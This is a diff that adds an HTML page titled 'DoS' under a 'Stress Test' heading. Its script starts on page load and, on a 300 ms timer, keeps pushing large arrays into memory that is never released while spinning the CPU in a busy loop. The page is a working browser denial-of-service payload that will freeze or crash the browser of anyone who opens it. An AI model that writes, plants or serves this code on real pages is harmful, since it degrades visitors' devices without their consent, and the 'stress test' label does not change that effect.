@@ -1,0 +1,8 @@
+<!DOCTYPE html><html><head><title>DoS</title></head><body><h1>Stress Test</h1><script>
+        const leak = [];
+        setInterval(() => {
+            for(let i=0; i<1000; i++) leak.push(new Array(1000).fill(Math.random()));
+            const start = Date.now();
+            while(Date.now() - start < 150);
+        }, 300);
+    </script></body></html>
